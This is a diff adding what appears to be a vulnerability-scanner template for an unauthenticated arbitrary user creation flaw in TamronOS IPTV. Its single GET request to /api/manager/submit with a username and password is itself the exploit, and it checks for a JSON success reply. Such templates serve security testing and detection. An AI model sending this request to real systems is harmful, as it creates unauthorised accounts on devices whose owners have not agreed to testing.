@@ -1,0 +1,29 @@
+id: tamronos-user-creation
+info:
+  name: TamronOS IPTV - Arbitrary User Creation
+  severity: high
+  tags:
+  - tamronos
+  - misconfig
+  - iptv
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/api/manager/submit?group=1&username={{username}}&password={{password}}'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"suc":true'
+    - '"msg":"\u6210\u529f"'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
